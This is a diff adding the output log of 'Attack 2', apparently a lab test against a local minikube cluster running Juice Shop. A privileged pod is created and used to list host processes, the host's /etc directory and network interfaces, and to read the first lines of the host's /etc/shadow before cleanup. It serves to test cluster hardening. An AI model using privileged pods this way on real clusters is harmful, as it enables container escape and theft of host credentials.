@@ -1,0 +1,132 @@
+=== Attack 2: Creating Privileged Pod with Host Access ===
+
+Attempting to create privileged pod...
+pod/privileged-pod created
+
+Waiting for pod to be ready...
+pod/privileged-pod condition met
+
+--- Testing privileged access ---
+1. Checking if we can see host processes:
+PID   USER     TIME  COMMAND
+    1 root      0:00 {systemd} /sbin/init
+   94 root      0:00 /lib/systemd/systemd-journald
+  146 root      0:00 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups
+  279 100       0:00 /usr/bin/dbus-daemon --system --address=systemd: --nofork --nopidfile --systemd-activation --syslog-only
+  815 root      0:02 /usr/bin/containerd
+  840 root      0:33 /usr/bin/dockerd -H tcp://0.0.0.0:2376 -H fd:// --containerd=/run/containerd/containerd.sock -H unix:///var/run/docker.sock --default-ulimit=nofile=1048576:1048576 --tlsverify --tlscacert /etc/docker/ca.pem --tlscert /etc/docker/server.pem --tlskey /etc/docker/server-key.pem --label provider=docker --insecure-registry 10.96.0.0/12
+ 1189 root      0:14 /usr/bin/cri-dockerd --container-runtime-endpoint fd:// --pod-infra-container-image=registry.k8s.io/pause:3.10.1 --network-plugin=cni --hairpin-mode=hairpin-veth
+ 1418 root      0:29 /var/lib/minikube/binaries/v1.35.1/kubelet --bootstrap-kubeconfig=/etc/kubernetes/bootstrap-kubelet.conf --config=/var/lib/kubelet/config.yaml --hostname-override=minikube --kubeconfig=/etc/kubernetes/kubelet.conf --node-ip=192.168.49.2
+ 1864 root      0:00 /usr/bin/containerd-shim-runc-v2 -namespace moby -id 35ee22e3ef7152e0d0b1c21a7da08f0c5fc84ff3135564842c2a6c60c021050f -address /run/containerd/containerd.sock
+ 1948 root      0:00 /usr/bin/containerd-shim-runc-v2 -namespace moby -id 480f307f25a2ae0514a4d99f52f977fd0c0062e2a7907fd9e0874a45aa538d3b -address /run/containerd/containerd.sock
+ 1995 65535     0:00 /pause
+ 1999 65535     0:00 /pause
+ 2138 root      0:00 /usr/bin/containerd-shim-runc-v2 -namespace moby -id d6e6cb96b62083dff7888840eb759dc46a9ee29a398506dc2431fc91ba854463 -address /run/containerd/containerd.sock
+ 2161 root      0:00 /usr/bin/containerd-shim-runc-v2 -namespace moby -id 451d8e888d02f1cd98347a54f821e85b2cab80aa4c58439e4db20aaa9336899f -address /run/containerd/containerd.sock
+ 2244 root      0:07 kube-scheduler --authentication-kubeconfig=/etc/kubernetes/scheduler.conf --authorization-kubeconfig=/etc/kubernetes/scheduler.conf --bind-address=127.0.0.1 --kubeconfig=/etc/kubernetes/scheduler.conf --leader-elect=false
+ 2245 root      0:19 etcd --advertise-client-urls=https://192.168.49.2:2379 --cert-file=/var/lib/minikube/certs/etcd/server.crt --client-cert-auth=true --data-dir=/var/lib/minikube/etcd --feature-gates=InitialCorruptCheck=true --initial-advertise-peer-urls=https://192.168.49.2:2380 --initial-cluster=minikube=https://192.168.49.2:2380 --key-file=/var/lib/minikube/certs/etcd/server.key --listen-client-urls=https://127.0.0.1:2379,https://192.168.49.2:2379 --listen-metrics-urls=http://127.0.0.1:2381 --listen-peer-urls=https://192.168.49.2:2380 --name=minikube --peer-cert-file=/var/lib/minikube/certs/etcd/peer.crt --peer-client-cert-auth=true --peer-key-file=/var/lib/minikube/certs/etcd/peer.key --peer-trusted-ca-file=/var/lib/minikube/certs/etcd/ca.crt --snapshot-count=10000 --trusted-ca-file=/var/lib/minikube/certs/etcd/ca.crt --watch-progress-notify-interval=5s
+ 2397 root      0:00 /usr/bin/containerd-shim-runc-v2 -namespace moby -id 906c85b41a46577575f562af7643ff27b852e92a4cbec39627ddedd62dbfc46c -address /run/containerd/containerd.sock
+ 2415 root      0:00 /usr/bin/containerd-shim-runc-v2 -namespace moby -id e1fcc30c6a81b91758d3ff9769cae15bd6c3510066f52310a785ab0dd1adc420 -address /run/containerd/containerd.sock
+ 2484 65535     0:00 /pause
+
+2. Checking host filesystem access:
+total 644
+drwxr-xr-x    1 root     root          4096 May 26 21:14 .
+drwxr-xr-x    1 root     root          4096 Apr 18 22:37 ..
+-rw-------    1 root     root             0 Feb  2 00:00 .pwd.lock
+drwxr-xr-x    3 root     root          4096 Feb 18 23:49 X11
+-rw-r--r--    1 root     root          3040 May 25  2023 adduser.conf
+drwxr-xr-x    2 root     root          4096 Feb 18 23:49 alternatives
+drwxr-xr-x    8 root     root          4096 Feb  2 00:00 apt
+-rw-r--r--    1 root     root          1994 Sep  6  2025 bash.bashrc
+-rw-r--r--    1 root     root           367 Aug 25  2025 bindresvport.blacklist
+
+3. Checking network capabilities:
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host 
+       valid_lft forever preferred_lft forever
+2: tunl0@NONE: <NOARP> mtu 1480 qdisc noop state DOWN qlen 1000
+    link/ipip 0.0.0.0 brd 0.0.0.0
+3: gre0@NONE: <NOARP> mtu 1476 qdisc noop state DOWN qlen 1000
+    link/gre 0.0.0.0 brd 0.0.0.0
+4: gretap0@NONE: <BROADCAST,MULTICAST> mtu 1462 qdisc noop state DOWN qlen 1000
+    link/ether 00:00:00:00:00:00 brd ff:ff:ff:ff:ff:ff
+5: erspan0@NONE: <BROADCAST,MULTICAST> mtu 1450 qdisc noop state DOWN qlen 1000
+    link/ether 00:00:00:00:00:00 brd ff:ff:ff:ff:ff:ff
+6: ip_vti0@NONE: <NOARP> mtu 1480 qdisc noop state DOWN qlen 1000
+    link/ipip 0.0.0.0 brd 0.0.0.0
+7: ip6_vti0@NONE: <NOARP> mtu 1428 qdisc noop state DOWN qlen 1000
+    link/tunnel6 00:00:00:00:00:00:00:00:00:00:00:00:00:00:00:00 brd 00:00:00:00:00:00:00:00:00:00:00:00:00:00:00:00
+8: sit0@NONE: <NOARP> mtu 1480 qdisc noop state DOWN qlen 1000
+    link/sit 0.0.0.0 brd 0.0.0.0
+9: ip6tnl0@NONE: <NOARP> mtu 1452 qdisc noop state DOWN qlen 1000
+    link/tunnel6 00:00:00:00:00:00:00:00:00:00:00:00:00:00:00:00 brd 00:00:00:00:00:00:00:00:00:00:00:00:00:00:00:00
+10: ip6gre0@NONE: <NOARP> mtu 1448 qdisc noop state DOWN qlen 1000
+    link/[823] 00:00:00:00:00:00:00:00:00:00:00:00:00:00:00:00 brd 00:00:00:00:00:00:00:00:00:00:00:00:00:00:00:00
+11: eth0@veth4c1c2a4d: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 65535 qdisc noqueue state UP 
+    link/ether 0a:b6:1d:c1:02:f1 brd ff:ff:ff:ff:ff:ff
+    inet 192.168.49.2/24 brd 192.168.49.255 scope global eth0
+       valid_lft forever preferred_lft forever
+12: docker0: <NO-CARRIER,BROADCAST,MULTICAST,UP> mtu 1500 qdisc noqueue state DOWN 
+    link/ether be:3c:57:2a:d6:bf brd ff:ff:ff:ff:ff:ff
+    inet 172.17.0.1/16 brd 172.17.255.255 scope global docker0
+       valid_lft forever preferred_lft forever
+13: bridge: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP qlen 1000
+    link/ether 1e:03:7e:f2:c9:aa brd ff:ff:ff:ff:ff:ff
+    inet 10.244.0.1/16 brd 10.244.255.255 scope global bridge
+       valid_lft forever preferred_lft forever
+    inet6 fe80::1c03:7eff:fef2:c9aa/64 scope link 
+       valid_lft forever preferred_lft forever
+15: vethf034c329@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 3e:c9:56:c8:2e:1e brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::3cc9:56ff:fec8:2e1e/64 scope link 
+       valid_lft forever preferred_lft forever
+16: veth4c6ba686@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether ee:61:4d:0b:26:fa brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::ec61:4dff:fe0b:26fa/64 scope link 
+       valid_lft forever preferred_lft forever
+18: vethac1a116c@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 9a:f0:ad:44:0e:23 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::98f0:adff:fe44:e23/64 scope link 
+       valid_lft forever preferred_lft forever
+19: vethf70c606c@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether ce:51:bf:4f:af:1d brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::cc51:bfff:fe4f:af1d/64 scope link 
+       valid_lft forever preferred_lft forever
+20: veth0c418c54@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 62:e9:66:53:8b:18 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::60e9:66ff:fe53:8b18/64 scope link 
+       valid_lft forever preferred_lft forever
+21: veth9fcb30e2@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 02:b5:40:0b:da:69 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::b5:40ff:fe0b:da69/64 scope link 
+       valid_lft forever preferred_lft forever
+22: vethfe33aa0a@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether f6:61:cc:ab:f1:34 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::f461:ccff:feab:f134/64 scope link 
+       valid_lft forever preferred_lft forever
+23: veth4c1c2a4d@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 0a:98:9d:73:d8:48 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::898:9dff:fe73:d848/64 scope link 
+       valid_lft forever preferred_lft forever
+24: veth990f947a@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 96:dc:b3:8c:fd:b2 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::94dc:b3ff:fe8c:fdb2/64 scope link 
+       valid_lft forever preferred_lft forever
+26: veth841d25f5@eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master bridge state UP 
+    link/ether 0a:5e:d2:a1:b0:21 brd ff:ff:ff:ff:ff:ff
+    inet6 fe80::85e:d2ff:fea1:b021/64 scope link 
+       valid_lft forever preferred_lft forever
+
+4. Attempting to read host's /etc/shadow:
+root:*:20486:0:99999:7:::
+daemon:*:20486:0:99999:7:::
+bin:*:20486:0:99999:7:::
+sys:*:20486:0:99999:7:::
+sync:*:20486:0:99999:7:::
+
+Cleanup...
+pod "privileged-pod" deleted from juiceshop namespace
